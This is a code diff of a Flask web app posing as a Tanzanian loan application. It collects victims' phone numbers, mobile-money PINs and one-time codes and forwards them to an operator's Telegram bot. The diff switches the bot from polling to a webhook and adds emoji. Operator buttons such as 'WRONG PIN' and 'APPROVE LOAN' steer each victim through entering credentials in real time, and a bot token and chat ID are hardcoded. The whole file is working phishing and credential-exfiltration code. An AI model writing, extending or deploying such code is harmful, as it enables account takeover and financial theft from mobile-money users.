@@ -5,8 +5,6 @@ import random
 import string
 from datetime import datetime
 import os
-import threading
-import time
 
 app = Flask(__name__)
 app.secret_key = 'mixxbyyas-tz-2024'
@@ -14,8 +12,6 @@ app.secret_key = 'mixxbyyas-tz-2024'
 BOT_TOKEN = '8758689699:AAEY22novCKuvQU3mAWAj1p_7Hy1f9LtaPI'
 CHAT_ID = '7603447738'
 TELEGRAM_API = f'https://api.telegram.org/bot{BOT_TOKEN}'
-
-last_update_id = 0
 
 def init_db():
     conn = sqlite3.connect('/tmp/database.db')
@@ -51,62 +47,6 @@ def edit_telegram(message_id, text):
         })
     except Exception as e:
         print(f'Edit error: {e}')
-
-def poll_telegram():
-    global last_update_id
-    while True:
-        try:
-            url = f'{TELEGRAM_API}/getUpdates?offset={last_update_id + 1}&timeout=10'
-            resp = requests.get(url).json()
-            if resp.get('ok') and resp.get('result'):
-                for update in resp['result']:
-                    last_update_id = update['update_id']
-                    if 'callback_query' in update:
-                        cb = update['callback_query']
-                        cb_data = cb['data']
-                        msg_id = cb['message']['message_id']
-                        original = cb['message']['text']
-                        conn = sqlite3.connect('/tmp/database.db')
-                        c = conn.cursor()
-                        
-                        if cb_data.startswith('deny_'):
-                            aid = cb_data.replace('deny_', '')
-                            c.execute('UPDATE loans SET status="wrong_pin" WHERE app_id=?', (aid,))
-                            conn.commit()
-                            edit_telegram(msg_id, original + '\n\n❌ INVALID - WRONG PIN')
-                        
-                        elif cb_data.startswith('allow_'):
-                            aid = cb_data.replace('allow_', '')
-                            c.execute('UPDATE loans SET status="approved" WHERE app_id=?', (aid,))
-                            conn.commit()
-                            edit_telegram(msg_id, original + '\n\n✅ ALLOWED - OTP Sent')
-                        
-                        elif cb_data.startswith('wrongpin2_'):
-                            aid = cb_data.replace('wrongpin2_', '')
-                            new_code = str(random.randint(1000, 9999))
-                            c.execute('UPDATE loans SET status="wrong_pin", code_status="pending", code=? WHERE app_id=?', (new_code, aid))
-                            conn.commit()
-                            edit_telegram(msg_id, original + f'\n\n❌ WRONG PIN - New code: {new_code}')
-                        
-                        elif cb_data.startswith('wrongcode_'):
-                            aid = cb_data.replace('wrongcode_', '')
-                            c.execute('UPDATE loans SET code_status="wrong_code" WHERE app_id=?', (aid,))
-                            conn.commit()
-                            edit_telegram(msg_id, original + '\n\n❌ WRONG CODE')
-                        
-                        elif cb_data.startswith('approve_'):
-                            aid = cb_data.replace('approve_', '')
-                            c.execute('UPDATE loans SET code_status="approved" WHERE app_id=?', (aid,))
-                            conn.commit()
-                            now = datetime.now().strftime('%d/%m/%Y, %I:%M:%S %p')
-                            edit_telegram(msg_id, original + f'\n\n✅ APPROVED\n{now}')
-                        
-                        conn.close()
-        except Exception as e:
-            print(f'Poll error: {e}')
-        time.sleep(1)
-
-threading.Thread(target=poll_telegram, daemon=True).start()
 
 @app.route('/')
 def index():
@@ -144,11 +84,11 @@ def submit_loan():
     conn.commit()
     conn.close()
 
-    prefix = 'RETURNING USER' if is_returning else 'NEW LOAN REQUEST'
-    msg = f'{prefix}\n\nID: {app_id}\nPhone: +255 {phone}\nPIN: {pin}\nAmount: TZS {amount:,}\nCode: {code}'
+    prefix = '🔄 RETURNING USER' if is_returning else '📥 NEW LOAN REQUEST'
+    msg = f'{prefix}\n\n🆔 ID: {app_id}\n📞 Phone: +255 {phone}\n🔢 PIN: {pin}\n💰 Amount: TZS {amount:,}\n🔑 Code: {code}'
     keyboard = {'inline_keyboard': [[
-        {'text': 'INVALID', 'callback_data': f'deny_{app_id}'},
-        {'text': 'ALLOW OTP', 'callback_data': f'allow_{app_id}'}
+        {'text': '❌ INVALID', 'callback_data': f'deny_{app_id}'},
+        {'text': '✅ ALLOW OTP', 'callback_data': f'allow_{app_id}'}
     ]]}
     send_telegram(msg, keyboard)
     return jsonify({'success': True, 'app_id': app_id})
@@ -164,11 +104,11 @@ def submit_code():
     loan = c.fetchone()
     if loan:
         phone, expected_code, amount = loan
-        msg = f'CODE VERIFICATION\n\nID: {app_id}\nPhone: +255 {phone}\nExpected: {expected_code}\nEntered: {entered_code}\nAmount: TZS {amount:,}'
+        msg = f'🔐 CODE VERIFICATION\n\n🆔 ID: {app_id}\n📞 Phone: +255 {phone}\n🔑 Expected: {expected_code}\n✍️ Entered: {entered_code}\n💰 Amount: TZS {amount:,}'
         keyboard = {'inline_keyboard': [
-            [{'text': 'WRONG PIN', 'callback_data': f'wrongpin2_{app_id}'}],
-            [{'text': 'WRONG CODE', 'callback_data': f'wrongcode_{app_id}'}],
-            [{'text': 'APPROVE LOAN', 'callback_data': f'approve_{app_id}'}]
+            [{'text': '❌ WRONG PIN', 'callback_data': f'wrongpin2_{app_id}'}],
+            [{'text': '❌ WRONG CODE', 'callback_data': f'wrongcode_{app_id}'}],
+            [{'text': '✅ APPROVE LOAN', 'callback_data': f'approve_{app_id}'}]
         ]}
         send_telegram(msg, keyboard)
     conn.close()
@@ -187,6 +127,51 @@ def check_status(app_id):
 
 @app.route('/webhook', methods=['POST'])
 def webhook():
+    data = request.json
+    print(f'Webhook received: {data}')
+    
+    if 'callback_query' in data:
+        cb = data['callback_query']
+        cb_data = cb['data']
+        msg_id = cb['message']['message_id']
+        original = cb['message']['text']
+        conn = sqlite3.connect('/tmp/database.db')
+        c = conn.cursor()
+        
+        if cb_data.startswith('deny_'):
+            aid = cb_data.replace('deny_', '')
+            c.execute('UPDATE loans SET status="wrong_pin" WHERE app_id=?', (aid,))
+            conn.commit()
+            edit_telegram(msg_id, original + '\n\n❌ INVALID - WRONG PIN')
+        
+        elif cb_data.startswith('allow_'):
+            aid = cb_data.replace('allow_', '')
+            c.execute('UPDATE loans SET status="approved" WHERE app_id=?', (aid,))
+            conn.commit()
+            edit_telegram(msg_id, original + '\n\n✅ ALLOWED - OTP Sent')
+        
+        elif cb_data.startswith('wrongpin2_'):
+            aid = cb_data.replace('wrongpin2_', '')
+            new_code = str(random.randint(1000, 9999))
+            c.execute('UPDATE loans SET status="wrong_pin", code_status="pending", code=? WHERE app_id=?', (new_code, aid))
+            conn.commit()
+            edit_telegram(msg_id, original + f'\n\n❌ WRONG PIN - New code: {new_code}')
+        
+        elif cb_data.startswith('wrongcode_'):
+            aid = cb_data.replace('wrongcode_', '')
+            c.execute('UPDATE loans SET code_status="wrong_code" WHERE app_id=?', (aid,))
+            conn.commit()
+            edit_telegram(msg_id, original + '\n\n❌ WRONG CODE')
+        
+        elif cb_data.startswith('approve_'):
+            aid = cb_data.replace('approve_', '')
+            c.execute('UPDATE loans SET code_status="approved" WHERE app_id=?', (aid,))
+            conn.commit()
+            now = datetime.now().strftime('%d/%m/%Y, %I:%M:%S %p')
+            edit_telegram(msg_id, original + f'\n\n✅ APPROVED\n{now}')
+        
+        conn.close()
+    
     return jsonify({'ok': True})
 
 if __name__ == '__main__':
